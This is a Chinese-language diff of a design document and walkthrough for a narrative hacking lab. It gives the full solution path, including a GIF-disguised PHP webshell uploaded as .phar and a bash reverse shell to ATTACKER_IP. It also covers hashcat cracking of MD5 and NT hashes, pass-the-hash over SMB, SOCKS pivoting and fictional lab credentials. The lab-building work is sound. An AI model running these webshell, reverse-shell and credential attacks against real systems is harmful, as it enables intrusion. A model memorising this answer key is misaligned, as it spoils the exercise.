@@ -46,7 +46,7 @@
 1. **漏洞機制原封不動沿用 VulnCastle**，只換敘事外皮（原始清單見 `legacy-mechanics.md`，那是凍結記錄，不隨後續修剪更新）。理由見 `BLACK_ARCHIVE_Modification_Plan.md` §19。**這份清單本身在第十三輪後已經不等於目前的實際漏洞集合**——見原則 7。
 2. **沒有 CTF 解謎感**：沒有 Base64/ROT/steganography/密碼謎語，所有「解謎」都是資安 enumeration 或劇情層面的交叉比對。
 3. **資安 ≠ 唯一難度來源**：這一輪修正後，加入了三個純粹靠推理才能解開的節點（見第 3.3、4.4、5.4 節），不是打完漏洞就結束。
-4. **不要 brute force 當主要 progression**：每一組要用到的密碼都有合法（非暴力破解）的發現管道，見附錄 B。
+4. **不要 brute force 當主要 progression**：每一組要用到的密碼都有合法的發現管道，見附錄 B。第二十二輪補充：這裡禁的是「對登入頁／SSH 一直猜密碼」這種線上暴力破解——那仍然不是任何一關的預期解。但 webmail 的無鹽 MD5 跟 DB 裡那列 SMB 的 NT hash，是玩家先透過合法管道拿到雜湊（讀 `webmail.py`、讀 `service_accounts` 列）之後，再離線用 rockyou/hashcat 還原，這屬於預期攻擊路徑。離線破解既有雜湊 ≠ 對服務猜密碼，兩者不要混為一談。
 5. **Flag 不是 `FLAG{}`**：每個原本的 flag 節點都換成一份真的文件（memo / DB 列 / SMB 檔案 / admin panel 紀錄）。
 6. **這不是一個「為了被駭而存在」的環境，是一個真環境，玩家只是恰好在調查它**：這一輪特別加強了訊噪比——搜尋索引從 3 筆加到 7 筆（另外 4 筆是普通對照組）、`/notes/` 從 3 個檔案加到 6 個、webmail 從 3 封信加到 11 封、`service_accounts` 加了 2 筆死線索、SMB 三個分享都各加了 1 份純填充文件。這些新增內容**全部跟劇情/漏洞無關**，目的是讓玩家自己分辨「這個值得看」跟「這只是辦公室的日常雜物」，而不是每個列出來的東西都注定是線索。下面每一節看到「純填充」「死線索」字樣的地方，都是刻意加入的噪音，不是漏改的殘留內容。
 7. **一條攻擊鏈，不要多餘的漏洞**（第十三輪起）：每個 host 只保留一條通到下一關的必經路徑；「多選一」的立足點/提權分支、跟主線拿到同一份東西的第二條路、以及打穿也不會給你任何額外資訊的漏洞（純示範用的 SSRF/command injection/path traversal、無認證但完全沒東西可拿的 Redis），一律砍掉，不當「反正留著也沒差」的裝飾。判斷標準：**兩個漏洞如果拿到一樣的東西，只留一個；一個漏洞如果拿完之後沒有任何新資訊、也不是往下一關的必經路，直接砍**。FRONTIER、RELAY 現在都沒有本機 root 提權——兩台的 root 本來就解鎖不了任何東西，留著只是「反正可以打」的兔子洞。細節見 `../Answer/evidence-map.md` 第十三輪。
@@ -89,20 +89,23 @@ curl "http://TARGET:8080/?page=search&q=Farrow"
 
 `?q=` 原本有 reflected XSS，`?page=ping` 原本有 command injection，`?page=notes&file=` 原本有 path traversal——這三個都跟 upload 一樣能拿到 www-data，屬於「多選一但拿到同一個東西」，第十三輪已經全部修掉，只留 upload 這一條唯一的立足點（理由見原則 7）。`ping` 頁面本身還在（`escapeshellarg()` + hostname 格式驗證，正常能 ping），`notes` 也還在（`basename()` 擋掉 `../` traversal），只是不再是漏洞。
 
-### 2.3 拿初始立足點（www-data）
+### 2.3 拿初始立足點（www-data）——上傳頁要先掃出來，只有 `.phar` 繞得過
 
-`?page=upload`（Case File Intake）的頁面文字這一輪改寫過：現在明講「這是案件結案後唯一還能新增/補正文件的管道」，首頁的系統公告也同步改成一樣的說法。玩家會去碰這個功能，理由是「這 3 筆案件的原始 intake 資料是從哪裡進來的、能不能透過同一個管道拿到更多」，而不是單純「CTF 網站有 upload 就該測」——底層漏洞完全沒變，只是玩家抵達這裡的理由不一樣了。
+**先定位**（第二十二輪硬化後）：Case File Intake 這一輪從側欄（`$NAV`）拿掉了，只保留在 `content.php` 的 `$UNLISTED` 路由裡——`?page=upload` 仍然 route，但玩家在首頁看不到它。`/notes/`、`/uploads/` 的 nginx autoindex 也關了（見 2.4）。所以要先用 `ffuf` 掃 `?page=FUZZ` 把隱藏的 `upload` 找出來（或直接猜）。頁面文字維持「案件結案後唯一還能補件的管道」的框架，玩家測它的理由是調查動機，不是「CTF 慣例」。
 
-**Unrestricted Upload**：`?page=upload` 用 `getimagesize()` 擋掉非圖片檔（todo.txt 標成 SEC-1188 已修），但沒有 extension allowlist、沒有 rename，`.php` 副檔名照樣被 php-fpm 執行。`getimagesize()` 只檢查檔頭結構，不驗證檔案其餘內容 —— 在合法 GIF 檔頭（`GIF89a` + 最小 logical screen descriptor）後面直接接 PHP payload 即可過檢查，且必須手動拼 multipart body（Burp Repeater 或 curl `--data-binary`），不能只是在檔案選擇對話框挑一個 `.php`：
+**副檔名黑名單 + 只有 `.phar` 可執行**（第二十二輪硬化重點）：`?page=upload` 現在有兩層檢查——(1) 副檔名黑名單：`php php3 php4 php5 php7 php8 phps pht phtml shtml cgi pl py sh htaccess` 全擋；(2) `getimagesize()` 仍然要求是可解碼的圖片。黑名單**漏了 `.phar`**，而 nginx 的 handler 這一輪從 `\.php$` 放寬成 `\.(php|phtml|phar)$`（fpm 的 `security.limit_extensions` 同步放行 `.php .phtml .phar`，敘事上是舊 Apache vhost 的 AddHandler 清單沒收乾淨）。於是唯一同時「繞過黑名單」又「被 php-fpm 執行」的副檔名就是 `.phar`。`.phtm`/`.inc`/`.php.jpg` 這類雖然也繞得過黑名單、也上傳得了，但 nginx 不會交給 fpm，只當靜態檔案送出，不執行——是故意的死路，確認玩家真的理解「繞黑名單」跟「被當 PHP 執行」是兩件事。
+
+payload 用合法 GIF 檔頭（`getimagesize()` 只看檔頭）後接 PHP，存成 `.phar`，手動拼 multipart body（curl `-F` 或 Burp）：
 ```bash
-printf 'GIF89a\x01\x00\x01\x00\x80\x00\x00\x00\x00\x00\x00\x00\x00\x00<?php system($_GET["c"]); ?>' > shell.php
-curl -F "file=@shell.php;type=image/gif" "http://TARGET:8080/?page=upload"
-curl "http://TARGET:8080/uploads/shell.php?c=id"
+printf 'GIF89a\x01\x00\x01\x00\x80\x00\x00\x00\x00\x00\x00\x00\x00\x00<?php system($_GET["c"]); ?>' > shell.phar
+curl -F "file=@shell.phar;type=image/gif" "http://TARGET:8080/?page=upload"
+curl "http://TARGET:8080/uploads/shell.phar?c=id"   # uid=33(www-data)
 ```
 
-**這一輪新增，第一次拿到程式碼執行後的即時故事回饋**：`/var/backups/roster/reyes_scratch.txt`——T. Reyes 自己留下、從沒打算被讀到的私人筆記，不在 `notes/` 目錄底下、nginx 沒有服務這個路徑，`?page=notes&file=` 的 `basename()` 限制也構造性地碰不到它（`../` 會被收斂回 `notes/` 目錄內），**只有真的拿到程式碼執行、能讀任意檔案系統路徑之後才碰得到**：
+**第一次拿到程式碼執行後的即時故事回饋 + 密碼來源**：`/var/backups/roster/reyes_scratch.txt`——T. Reyes 自己留下、從沒打算被讀到的私人筆記，不在 `notes/` 目錄底下、nginx 沒有服務這個路徑，`?page=notes&file=` 的 `basename()` 限制也構造性地碰不到它（`../` 會被收斂回 `notes/` 目錄內），**只有真的拿到程式碼執行、能讀任意檔案系統路徑之後才碰得到**。同一個 shell 的另一個關鍵用途是讀 `/opt/webmail/webmail.py`，拿到 webmail 密碼的 MD5 digest（見 2.5）：
 ```bash
-curl "http://TARGET:8080/uploads/shell.php?c=cat+/var/backups/roster/reyes_scratch.txt"
+curl "http://TARGET:8080/uploads/shell.phar?c=cat+/var/backups/roster/reyes_scratch.txt"
+curl "http://TARGET:8080/uploads/shell.phar?c=cat+/opt/webmail/webmail.py"
 ```
 內容是 2.2 節案件卡上那個新欄位的「人工版驗證」：T. Reyes 自己把整個索引的已結案案件都比對過一輪，確認就是這 3 筆案件、只有這 3 筆帶著 `transfer_ref`，其他已結案案件全部是空的。玩家在拿到第一個 shell 後幾秒鐘內，就能得到一個「只有突破後才確認得到」的故事事實，形成正回饋，而不是純技術上的立足點——但這裡仍然只是「確認異常真的存在、且被人注意到但沒人深究」，不解答異常是什麼，跟 §2.6 的推理節奏一致。
 
@@ -113,29 +116,44 @@ curl "http://TARGET:8080/?page=notes&file=todo.txt"
 ```
 `welcome.txt` 第一次出現「SPINDLE」這個退役系統代號；`todo.txt` 暗示有案件的 transfer reference 對不起來，但被當成「批次匯入的假影」揭過。
 
-**關鍵一步**：`/notes/` 目錄本身有 autoindex 誤設（真實世界常見的 misconfig），可以列出導覽列沒連結的檔案：
+**autoindex 關掉了（第二十二輪硬化）**：`/notes/` 跟 `/uploads/` 的 nginx `autoindex` 這一輪改成 `off`，直接 GET 目錄回 **403**。檔案本身還是服務得到（`GET /notes/accounts.txt` → 200），只是不再列目錄——所以玩家不能靠目錄列表一次看光，要嘛早就從別處知道檔名，要嘛用 `ffuf` 掃 `/notes/FUZZ.txt`：
 ```bash
-curl "http://TARGET:8080/notes/"
-curl "http://TARGET:8080/?page=notes&file=credential_rotation_status.txt"
+curl -s -o /dev/null -w '%{http_code}\n' "http://TARGET:8080/notes/"      # 403
+curl "http://TARGET:8080/notes/accounts.txt"                              # 200，按名字取
 ```
-`/notes/` 目錄實際列出 **7 個檔案**，多出來的 4 個（`parking_permit_renewal.txt`、`elevator_status.txt`、`supply_closet_note.txt`、`t_reyes_annual_review_2546.txt`）是純填充內容，跟劇情/漏洞無關——刻意讓這個 autoindex 看起來像真的辦公室共用資料夾裡會有的雜物，不是「一列出來就知道哪個檔案是重點」。`t_reyes_annual_review_2546.txt` 是 T. Reyes 本人的年度考核，純粹強化他既有的抱怨語氣（跟 todo.txt 一致），不帶線索，會掛他的頭像。
+`/notes/` 底下的檔案裡，4 個（`parking_permit_renewal.txt`、`elevator_status.txt`、`supply_closet_note.txt`、`t_reyes_annual_review_2546.txt`）是純填充，跟劇情/漏洞無關。`t_reyes_annual_review_2546.txt` 是 T. Reyes 的年度考核，純粹強化他的抱怨語氣，會掛他的頭像。
 
-`credential_rotation_status.txt` 這份文件現在只回報「terminal/webmail 人員帳號」的輪替狀態，不再一次性倒出四組帳密：`devuser` 已在去年稽核後完成 first-login 輪替（死線索）、`deploy` 已隨舊系統一併停用（死線索），只有 `sysadmin` 還卡在 Security 簽核。這份文件明確寫「機器/服務帳號由 Ops 另外追蹤」——`backup` 帳號完全不在這份清單裡，它的密碼只能靠 3.3 節 relay 的 `service_accounts` 資料表另外找到，兩條發現管道刻意分開，不是同一份文件重複重用。頁面上如果順手看一下 `?page=notes&file=welcome.txt` 旁邊列的其他人員，會看到 T. Reyes 的頭像（`t_reyes.jpg`，真實照片素材）掛在留言旁邊——純粹增加真實感，不帶任何線索。
+`accounts.txt`（**第二十二輪從 `credential_rotation_status.txt` 改名**）只回報「terminal/webmail 人員帳號」的輪替狀態：`devuser` 已輪替（死線索）、`deploy` 已停用（死線索），只有 `sysadmin` 還卡在 Security 簽核、還在用範本預設值。`backup` 帳號不在這份清單裡，它的密碼只能靠 3.3 節 relay 的 `service_accounts` 另外找到。
 
-**這一輪拆開的密碼線索**：`credential_rotation_status.txt` 這一輪不再直接寫出 `sysadmin:admin123` 這組明文帳密，只講「`sysadmin` 從來沒經過 first-login 輪替，還在用 provisioning 範本的預設值（範本目前的預設值可以查新人須知）」；真正的預設值 `admin123` 搬到 `welcome.txt`（2.4 節本來就會讀到）裡，用一句跟任何特定帳號無關的通用政策描述（「每個新開的帳號都還是用同一套 provisioning 範本，直到有人強制輪替」）交代。玩家要自己把「A：範本預設密碼是 admin123」+「B：sysadmin 沒輪替、還在用範本預設值」兩份獨立文件的資訊接起來，才能推出 `sysadmin/admin123`——沒有增加任何猜測/解謎難度（兩份文件都直接讀得到，密碼本身完全沒有變複雜），純粹是把「设计者把鑰匙直接放在一個檔案裡」的感覺，換成「玩家自己做了一步推論」。
+**密碼不再寫在文件裡（第二十二輪硬化重點）**：舊版是把 `admin123` 拆成 `accounts.txt`（哪個帳號沒輪替）+ `welcome.txt`（範本預設值是什麼）兩份合起來推。這一輪更進一步——`accounts.txt` 只說 `sysadmin` 還在用「一個字典單字後面接幾個數字」的預設密碼（Security 抱怨多年的那種），`welcome.txt` 連範本預設值都不再寫（「上次稽核之後不寫了，需要的話親自來 Systems 拿」）。**任何文件都不含明文密碼**；真正拿到密碼的唯一路徑是 2.5 節：用 webshell 讀出 webmail 原始碼裡存的無鹽 MD5 digest，再離線破解。這把「推論一步」升級成「真的要跑一次 hash cracking」，是標準 HTB-easy 手感，不是暴力猜登入（見原則 4）。
 
-### 2.5 Webmail（8025）— 憑證重用的起點
+### 2.5 Webmail（8025）— 破 MD5 digest 拿密碼
 ```bash
-curl -X POST http://TARGET:8025/login --data "user=sysadmin&pass=admin123"   # 302 -> /inbox，設 session cookie
+# (前置) 用 2.3 的 webshell 讀原始碼
+curl "http://TARGET:8080/uploads/shell.phar?c=cat+/opt/webmail/webmail.py"
 ```
-webmail 的登入帳號 `sysadmin` 剛好也是 base image 的真實 OS 帳號 — 這是刻意設計的「密碼重用」示範，不是巧合。
+`webmail.py` 的 `USERS` 這一輪不存明文、改存**無鹽 MD5**（敘事：稽核後 provisioning 把密碼改成 hash 存，但只是把原值 md5 一下，沒加鹽）：
+```python
+USERS = {
+    "sysadmin": "7c6fcedd3e8c1b6e7f52391ed9aaa4d9",   # unsalted md5
+    "devuser":  "09c22362404c714872bd726ab42a6bef",   # 已輪替，死線索，不在 rockyou
+}
+# 登入檢查：md5(pw) == digest
+```
+拿 rockyou + hashcat（MD5 = mode 0）破：
+```bash
+echo 7c6fcedd3e8c1b6e7f52391ed9aaa4d9 > h.txt
+hashcat -m 0 -a 0 h.txt rockyou.txt        # → sierra117
+curl -c cookie.txt -X POST http://TARGET:8025/login --data "user=sysadmin&pass=sierra117"   # 302 -> /inbox
+```
+`sysadmin / sierra117` **只開 webmail**——各主機密碼不再重用（第二十二輪拆開了舊版「`admin123` 到處通」）。`devuser` 的 digest 不在 rockyou 裡、也用不到（帳號已輪替）。
 
-**這一輪清掉的兩條冗餘旁路**：webmail 原本同時有兩種不用密碼就能讀信箱的方式——`/debug` 端點洩漏環境變數拿到 `duty.admin/MailP@ss2024`（一組跟主線密碼重用主題無關、且從沒被其他地方消費過的次要帳密）；`/inbox` 本身完全沒有 session 驗證，直接 GET 就能看到全部信件，等於讓 2.4 節辛苦推出來的 `sysadmin/admin123` 變得可有可無。兩條路只留一條：`/debug` 整個端點連同 Dockerfile 裡那三個只為了餵它的 stale env var 一起移除；`/inbox` 補上跟 CAIRN Records Terminal 同一套 session cookie 機制，沒有有效 cookie 一律 302 回登入頁。現在讀信箱唯一的路，就是 2.4 節推論出來的那組密碼——這是唯一保留、也是唯一跟故事有關的那條 credential 路徑。
+**早先清掉的兩條冗餘旁路**：webmail 原本有 `/debug` 洩漏 env var、以及 `/inbox` 完全沒 session 驗證兩條「不用密碼讀信箱」的路，第十七輪已經移除/補上 session cookie。現在讀信箱唯一的路就是破出來的 `sierra117`。
 
 登入後看 `/inbox`（**共 18 封信**）。18 封裡有 **7 封跟劇情/漏洞有關**，剩下 11 封是刻意加的填充信件（合規訓練提醒、停水通知、電梯維修、印表機耗材、印表機抱怨、午餐訂購閒聊、patch window 通知、物料補貨、門禁卡停用，加上 3 封 2555 年的近期信件——新印表機、Q1 費用報告、消防演習——確保這個信箱看起來是「現在還在用」，不是一個停在 2547 年的歷史快照）——玩家要自己從一堆無聊的辦公室信件裡認出哪幾封重要，這是這輪特別加強的「訊噪比」設計，不是隨便塞信件湊數。
 
 七封關鍵信（依收件時間混雜在其他信件中間，不會排在一起）：
-1. "LEDGER Terminal Access" — 提到一個叫 `svc-relay` 的帳號，**這是死線索**（該帳號根本不存在），但正確指出目標是 `relay.internal`。
+1. "LEDGER Terminal Access" — 先丟一個死線索帳號 `svc-relay / R3lay!Access9`（信裡自己就說不存在、別找），但同一封信接著交代 **SYS-4419**：gateway 的 SSH 認證跟 ROSTER 拆開後，RELAY 上共用的值班登入 `sysadmin` 被重設成臨時密碼 **`Ldgr-Duty#4471`**——這才是進 RELAY 的鑰匙，跟 webmail 的 `sierra117` 不是同一組（第二十二輪：各主機密碼不再重用）。也正確指出目標是 `relay.internal`。
 2. "LEDGER sandbox refresh" — `root / S3cretDB!2024`，跟後面 RELAY 的 DB root 密碼**互相驗證**（多來源交叉確認同一組密碼，強化玩家信心）。
 3. "New Case Handler Onboarding" — 官方說法定調「這只是 SPINDLE 遺留的匯入假影」，跟 todo.txt 的說法一致，替後面的官方稽核回應（3.4 節）先埋一個伏筆。
 4. "RE: RE: SPINDLE decommission - final sign-off checklist" — 巢狀引言的多部門工單串（Compliance 的 S. Andrade、Records 的 N. Okafor、Systems 的 T. Reyes 各答一段），N. Okafor 在裡面**當下**就抱怨過 transfer_ref 對不起來、被上級用「已知的migration artifact」打發——這是玩家在 Act I 就能看到、但要到 Act III 才會意識到重要性的伏筆，也是 N. Okafor 這個名字第一次出現在玩家眼前。
@@ -156,7 +174,7 @@ webmail 的登入帳號 `sysadmin` 剛好也是 base image 的真實 OS 帳號 �
 **為什麼「純屬巧合」站不住腳，但「官方在說謊」也還站不住腳**：三個獨立來源（新人口頭傳承、系統人員私人待辦、Records 正式公告）如果真的各自獨立寫成，措辭不會近乎逐字相同——這是巧合說法的第一個破口。但即使措辭統一證明了「有人在統一口徑」，也還沒證明「統一的口徑是假的」：也可能真的就是一次批次匯入雜訊，只是剛好被寫進標準話術範本、大家照樣複製貼上，這種官僚惰性完全合理，不需要陰謀就能解釋統一措辭本身。真正讓「純屬雜訊」站不住腳的，是第 3 點的統計訊號（剛好黏著 LONGSHORE 名單裡的名字、剛好持續好幾年）——雜訊不會系統性地只黏著特定幾個名字。這正是這個節點停在「懷疑」而不是「結論」的原因：現有證據排除得掉「這是隨機雜訊」，但排除不掉「這是官僚惰性複製貼上，剛好蓋住了真正有問題的案子」與「這是刻意的統一說法」兩者之間的差別——這個差別要到 Act II/III 才有實質證據可以判斷。
 
 ### Act I 結論（玩家此時應該知道的）
-三筆名字是真的、系統裡有個叫 SPINDLE 的退役系統、有個叫 LEDGER 的內部系統、拿到一組會員密碼 `sysadmin/admin123`；而且應該已經對「這只是遷移假影」這句官方說法產生懷疑——不是因為看到了矛盾的證據（那是 Act II 的事），而是因為這句話太一致、用得太剛好，剛好只蓋住這三個名字。**還不知道** ONI 涉入這起案件、不知道 Section III 這個內部單位，也不知道這起案件跟 SPARTAN-II 有什麼關係，更還沒有任何實質證據能反駁官方說法。
+三筆名字是真的、系統裡有個叫 SPINDLE 的退役系統、有個叫 LEDGER 的內部系統、破出一組 webmail 密碼 `sysadmin/sierra117`、並從信箱拿到進 RELAY 的 SSH 密碼 `Ldgr-Duty#4471`；而且應該已經對「這只是遷移假影」這句官方說法產生懷疑——不是因為看到了矛盾的證據（那是 Act II 的事），而是因為這句話太一致、用得太剛好，剛好只蓋住這三個名字。**還不知道** ONI 涉入這起案件、不知道 Section III 這個內部單位，也不知道這起案件跟 SPARTAN-II 有什麼關係，更還沒有任何實質證據能反駁官方說法。
 
 ---
 
@@ -170,7 +188,7 @@ webmail 的登入帳號 `sysadmin` 剛好也是 base image 的真實 OS 帳號 �
 ```bash
 # 1. 從 webshell 開一個 bash reverse shell 回自己的 nc listener
 nc -lvnp 4444        # 攻擊機這邊先聽
-curl "http://TARGET:8080/uploads/shell.php?c=bash+-c+'bash+-i+>%26+/dev/tcp/ATTACKER_IP/4444+0>%261'"
+curl "http://TARGET:8080/uploads/shell.phar?c=bash+-c+'bash+-i+>%26+/dev/tcp/ATTACKER_IP/4444+0>%261'"
 
 # 2. reverse shell 接到之後升級成真正的 TTY（frontier 的 base image 有 python3）
 python3 -c 'import pty; pty.spawn("/bin/bash")'
@@ -180,7 +198,7 @@ export TERM=xterm
 
 # 3. 現在有真正的互動式終端機了，直接 ssh 進 relay（dmz 網段內互通，不用任何 port 映射）
 ssh sysadmin@172.20.1.12        # 或 ssh sysadmin@relay.internal
-# 密碼：admin123（跟 webmail 同一組）
+# 密碼：Ldgr-Duty#4471（webmail SYS-4419 那封信給的，不是 webmail 的 sierra117——各主機一組）
 ```
 relay 是 dual-homed：DMZ 側 `172.20.1.12`、Internal 側 `10.10.0.12`。SSH 進去之後，這台機器本身也在 172.20.1.0/24 上，如果你不想每次都真的 SSH 進去，其實可以直接從 frontier 的 container 對 relay 的 dmz IP 做內部掃描，直連 relay 的 `3000`（API）、`3306`（MariaDB）——因為 dmz 是普通 bridge network，同網段互通，這是刻意保留的「已經在內網就能少走一步」彈性，不是必經路徑；但要讀 relay 本機檔案系統（`/etc/ledger/sync.conf`，見 3.3b）還是需要真正的 shell。
 
@@ -211,13 +229,13 @@ SELECT * FROM service_accounts;
 ```
 | service_name | username | password | host |
 |---|---|---|---|
-| CAIRN Fileshare | sysadmin | admin123 | cairn.internal |
-| Gateway Maintenance SSH | backup | backup | relay.internal |
+| CAIRN Fileshare | sysadmin | `094a00b344f30bd97254e4626887f893`（**NT hash**，非明文） | cairn.internal |
+| Gateway Maintenance SSH | backup | `bkp_9Vq2-Lr7Tz`（明文） | relay.internal |
 | Floor Print Server | printsvc | printsvc | printsvc.internal:9100（死線索，host 不回應） |
 | Conference Room Booking | booking-svc | B00king2019 | roombook.internal:80（死線索，兩年前系統換掉了，只是沒人下架這筆） |
 | Vending Machine Telemetry | vendtel | vendtel | vendtel.internal:8081（死線索，回報庫存用，跟劇情完全無關） |
 
-`service_accounts` 現在共 **5 筆**，其中後三筆是純填充的死線索——真實環境裡這種「早就沒用但沒人清理的舊帳號」很常見，故意留著讓玩家自己判斷哪些值得追。CAIRN Fileshare 這筆再次驗證「同一組密碼到處重複用」（Samba 跟 SSH/webmail 共用）。**這張表不再直接給出 CAIRN Records Terminal 的帳密**——那組憑證要靠下一步的環境探索才找得到，不是單純 `SELECT *` 就拿到下一關全部鑰匙。（第十三輪移除了原本的「CAIRN Cache」一筆：那是 archive 上一個無認證的 Redis，除了「存在、沒東西可拿」之外沒有任何獨有資訊，整個 Redis 服務已經從 archive 拿掉。）
+`service_accounts` 共 **5 筆**，後三筆是純填充死線索。**第二十二輪硬化重點**：CAIRN Fileshare 這一筆的密碼欄現在存的是 archive passdb 的 **NT hash**（`094a…`），不是明文（備註寫「稽核後 plaintext 不再留在這裡，crack 它、或 pass-the-hash——legacy SMBv1 的 NTLM 認證還開著」）。要拿到可用的 SMB 密碼，得 `hashcat -m 1000 rockyou` 破出 `microfilm`，或直接拿 NT hash 做 pass-the-hash（見 4.2）。這組密碼**跟 webmail（`sierra117`）、RELAY SSH（`Ldgr-Duty#4471`）都不一樣**——各主機一組，不再是「同一組密碼到處重複用」。Gateway Maintenance SSH 那筆是 `backup / bkp_9Vq2-Lr7Tz`（第二十二輪也從 `backup/backup` 改掉），明文，是獨立的次要 SSH 路徑。**這張表不給 CAIRN Records Terminal 的帳密**——那組要在下一步的 `sync.conf` 找。（第十三輪移除了原本的「CAIRN Cache」Redis 一筆。）
 
 ```sql
 SELECT * FROM dependent_case_index;   -- 背景資料，共 10 筆：Act I 公開搜尋能查到的 7 筆全部都在這裡，
@@ -270,16 +288,20 @@ ssh -R 1080 <攻擊機自己的帳號>@ATTACKER_IP -N
 ```
 這樣攻擊機本機的 `127.0.0.1:1080` 就是一個 SOCKS 代理，背後走的是 relay 的網路視角（含 relay 能直連的 internal 網段）。接下來攻擊機自己的工具都透過 `proxychains4`（設定檔指向 `socks5 127.0.0.1 1080`）打：
 ```bash
-proxychains4 smbclient -L //cairn.internal/ -U sysadmin%admin123 -m NT1
+proxychains4 smbclient -L //cairn.internal/ -U sysadmin%microfilm -m NT1
 proxychains4 curl http://cairn.internal:8080/
 ```
 （也可以用 relay 上的 socat 自己搭別的轉發方式，這是保留給玩家自己選工具的部分——重點是 archive 完全隔離在 internal network，任何方法都得先真正落地在 relay 的執行環境裡才能出得去。）
 
-### 4.2 SMB（445，reuse `sysadmin/admin123`）
+### 4.2 SMB（445，`sysadmin` / `microfilm`——跟 webmail/SSH 都不同的第三組密碼）
+密碼來自 3.3 節 relay `service_accounts` 的 NT hash：`hashcat -m 1000 rockyou` 破出 `microfilm`，或不破直接 pass-the-hash。
 ```bash
-proxychains4 smbclient -L //cairn.internal/ -U sysadmin%admin123 -m NT1
+proxychains4 smbclient -L //cairn.internal/ -U sysadmin%microfilm -m NT1
+# 不破密碼直接 PtH（archive 的 NTLM/SMBv1 還開著）：
+proxychains4 smbclient -L //cairn.internal/ -U sysadmin --pw-nt-hash 094a00b344f30bd97254e4626887f893 -m NT1
 # public / confidential / backups
 ```
+`-m NT1` 是必要的（`smb.conf` 刻意 `server min protocol = NT1`）；若新版 smbclient 報 `NT_STATUS_INVALID_PARAMETER_MIX`，改用 `--option='client min protocol=NT1' --option='client max protocol=NT1'`，效果相同。
 
 **`public`**（guest 可讀寫，不需要密碼）：`welcome.txt`、`it_policy_reminder.txt`、`meeting_notes_disposition_q1.txt`、`records_retention_schedule.txt`、`regional_chat_export.txt`。後兩份是這輪新加的：
 - `records_retention_schedule.txt` — **帶線索，但要小心不要跟 root 文件的機制講反**。這份文件講兩件事：(1) 一般結案案件 30 年後會被標記進銷毀複審——Eli/Wren 這類 2517 年結案的案件，30 年後正好落在 2547 年，SPINDLE migration 前後那波「舊案件突然被重新翻出來」的行政活動有一部分就是這個常規複審造成的；(2) 但**disposition-hold 記錄（Farrow/07-B 那份低溫懸置單位）明文排除在常規複審排程之外**，只有在「持有系統本身被除役/遷移時」才會一併被拉出來做保管狀態複查——這句話才是真正對應 root 文件講的「SPINDLE 除役的標準檔案檢查把 07-B 列入審查清單」，不要讓玩家（或自己）誤以為是同一個 30 年排程機制觸發的，兩者是平行但不同的觸發路徑，只是剛好都落在 2547 年。
@@ -287,13 +309,13 @@ proxychains4 smbclient -L //cairn.internal/ -U sysadmin%admin123 -m NT1
 
 **`confidential`**（限定 `valid users = sysadmin`）：
 ```bash
-proxychains4 smbclient //cairn.internal/confidential -U sysadmin%admin123 -m NT1 \
+proxychains4 smbclient //cairn.internal/confidential -U sysadmin%microfilm -m NT1 \
   -c "get acquisition_directive_excerpt.txt; get acquisition_directive_scan.pdf; get disposition_order_2547-014.pdf; get legacy_service_credentials.txt; get cairn_backup_key; \
       get cairn_access_log_extract.txt; get petrov_i_performance_review_2518.txt; get spartan_designation_crosscheck.txt"
 ```
 - `acquisition_directive_excerpt.txt` / `acquisition_directive_scan.pdf`（掃描版）— **SPARTAN-II 名稱正式出現**的地方：2517 年的徵召指令，說明動機是「殖民地叛亂風險」而不是為了打星盟。這份文件交代的是「為什麼帶走、怎麼掩蓋」，不會告訴玩家「後來怎麼了」——那是另一組文件的事，見下方 4.2c。
 - `disposition_order_2547-014.pdf` — Cmdr. Petrov 簽署的正式處置令掃描版，跟 admin panel record 101 的內容是同一份文件的兩種呈現（一份是 web app 內文字，一份是真正的簽署掃描件），互相印證。
-- `legacy_service_credentials.txt` — 四組 base 帳密清單，第三次驗證同一批密碼。
+- `legacy_service_credentials.txt` — 舊的四組 base 帳密清單（`sysadmin:admin123`、`backup:backup` 等）。**第二十二輪後這份是死線索/紅鯡魚**：檔案開頭明寫「pre-2547、SYS-4419 之後每台主機各自換過密碼、這份只留作稽核軌跡」——這些密碼現在哪台都開不了（webmail 要破 MD5、SSH 是 `Ldgr-Duty#4471`、SMB 是 `microfilm`），刻意保留來測玩家會不會盲目套用一張舊密碼表。
 - `cairn_backup_key` — **真的 RSA 私鑰，主線必要**。這是拿到 archive 本機 shell 的唯一方式，見下方 4.2b。
 - `cairn_access_log_extract.txt` — **帶線索**。CAIRN 存取紀錄片段，只列時間戳跟動作，不解釋原因：`i.petrov` 在 2547-02-11 10:03 先 `RECORD_VIEW` 了 106（Farrow 的低溫轉移授權），10:19 對「07-B」做了一筆 `CUSTODY_STATUS_SET`——**注意這裡動的是一個獨立的保管狀態欄位，不是 106 這份文件本身的內容**，跟 root 文件講的「保管狀態被私自改掉，三份矛盾來源本身沒有被動過」完全對得上，不要寫成他改了 106 的文字內容。時間點跟 disposition order 101 同一天。不解答「為什麼」，只證明「他那天確實碰過那個欄位」，把 root 文件的答案佐證得更扎實，但不提前劇透。
 - `petrov_i_performance_review_2518.txt` — 純填充。刻意寫得平淡稱職，呼應「不要把 ONI 寫成卡通反派」的設計要求。
@@ -301,16 +323,16 @@ proxychains4 smbclient //cairn.internal/confidential -U sysadmin%admin123 -m NT1
 
 ### 4.2b 用找到的 key 拿 archive 本機 shell
 
-這台的 sshd 被獨立加固過：`PasswordAuthentication no`，`sysadmin/admin123` 對 SSH **完全無效**（Samba 不受影響，繼續吃這組密碼）——這是刻意設計，逼玩家不能單純密碼重用就跳過整個 Act III 直接拿 shell 提權。真正能登入的是上面 SMB confidential share 裡那把 `cairn_backup_key`：
+這台的 sshd 被獨立加固過：`PasswordAuthentication no`，連 SMB 的 `microfilm` 對 SSH 也**完全無效**（Samba 不受影響，繼續吃 `microfilm`）——這是刻意設計，逼玩家一定要先進 SMB confidential 拿到 key，不能靠任何密碼跳過整個 Act III 直接拿 shell 提權。真正能登入的是上面 SMB confidential share 裡那把 `cairn_backup_key`：
 ```bash
 chmod 600 cairn_backup_key
 proxychains4 ssh -i cairn_backup_key sysadmin@cairn.internal
 ```
-（走 4.1 節已經建立好的那條反向 SOCKS 隧道——`cairn_backup_key` 本身就是從那條隧道下載下來的，同一條路直接拿來 ssh 即可，不需要另外開一個 jump host；也可以把這把 key 傳進 relay 的 shell，直接從那裡 `ssh -i cairn_backup_key sysadmin@cairn.internal`，因為 relay 本身就有到 archive 的直接路由。）拿到這個 shell 之後才能做 4.6 的本機提權——`sudo -l`、`id`、`/etc/crontab` 這些 enumeration 都要在這個 shell 裡做，不是在 relay 的 shell 裡。
